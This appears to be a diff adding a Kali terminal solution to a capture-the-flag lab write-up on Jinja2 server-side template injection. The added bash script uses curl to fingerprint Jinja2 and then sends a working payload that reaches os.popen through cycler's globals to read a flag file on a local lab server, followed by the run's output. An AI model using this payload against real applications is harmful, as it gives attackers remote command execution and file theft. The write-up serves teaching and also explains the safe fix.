@@ -128,6 +128,36 @@ $ python3 solves/s21_ssti.py
 
 **Why it works:** `render_template_string("<h1>Hello " + name + "!</h1>")` makes the user's text part of the template program. The safe version passes data separately: `render_template_string("<h1>Hello {{ name }}!</h1>", name=name)`, which autoescapes it.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s21 -->
+_File: `challenges/web/scripts/lab/solves/s21_ssti.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 21 SSTI from a Kali terminal: {{7*7}} and {{7*'7'}} fingerprint Jinja2, then reach os.popen via cycler's globals.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/greet
+for p in '{{7*7}}' "{{7*'7'}}"; do echo "$p -> $(curl -s -G $U --data-urlencode "name=$p" | grep -o 'Hello[^<]*' | head -1)"; done
+curl -s -G $U --data-urlencode "name={{cycler.__init__.__globals__.os.popen('cat secret/ssti_flag.txt').read()}}" | tee /tmp/wk/w21 | grep -o 'FLAG{[^}]*}' | head -1
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w21 | head -1)"
+```
+<!-- END demo-kali s21 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s21 -->
+```text
+$ bash solves/s21_ssti.sh
+{{7*7}} -> Hello 49!
+{{7*'7'}} -> Hello 7777777!
+FLAG{jinja_globals_lead_to_os}
+[+] FLAG: FLAG{jinja_globals_lead_to_os}
+```
+<!-- END demo-kali-output s21 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
